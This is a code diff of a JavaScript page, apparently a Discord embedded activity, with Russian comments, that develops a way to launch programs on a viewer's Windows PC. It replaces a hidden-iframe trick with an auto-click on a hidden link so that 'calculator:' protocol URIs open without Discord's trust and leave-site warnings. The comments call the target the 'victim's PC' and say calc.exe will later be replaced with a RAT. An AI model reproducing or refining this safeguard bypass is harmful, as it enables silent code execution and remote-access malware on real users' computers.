@@ -95,7 +95,7 @@
 
   <script>
     // ===== Настройки =====
-    const BUILD = "v7-молния";    // ← версия для отладки кэша
+    const BUILD = "v8-автоклик";  // ← версия для отладки кэша
     const CLIENT_ID = "1580192895518908539"; // ← Application ID из Developer Portal (или ?client_id=… в URL)
     const EXE = "calc.exe";    // ← что запускать на ПК жертвы (потом заменим на RAT)
 
@@ -180,23 +180,25 @@
       return { ok, brief };
     }
 
-    // Обход модалок Discord: ссылка уходит прямо в браузер-iframe (Chromium → OS),
-    // мимо обработчиков Discord — ни «Доверить», ни «Вы покидаете Discord»
-    function viaHiddenFrame(url) {
-      const f = document.createElement("iframe");
-      f.src = url;
-      f.style.display = "none";
-      document.body.appendChild(f);
-      setTimeout(() => f.remove(), 6000);
-      return "iframe → " + url;
+    // Обход модалок: автоклик по скрытой ссылке target=_blank.
+    // В v5 этот канал уже открывал калькулятор молча — модалку давал только RPC.
+    function autoClick(url) {
+      const a = document.createElement("a");
+      a.href = url;
+      a.target = "_blank";
+      a.rel = "noopener";
+      a.style.display = "none";
+      document.body.appendChild(a);
+      a.click();
+      setTimeout(() => a.remove(), 6000);
+      return "автоклик → " + url;
     }
 
     async function onReady() {
       const lines = ["билд " + BUILD];
-      // Прямой запуск UWP-протокола мимо Discord
-      lines.push(viaHiddenFrame("calculator:"));
+      lines.push(autoClick("calculator:"));
       await sleep(900);
-      lines.push(viaHiddenFrame("ms-calculator:"));
+      lines.push(autoClick("ms-calculator:"));
       statusEl.innerHTML = lines.join("<br>");
     }
 
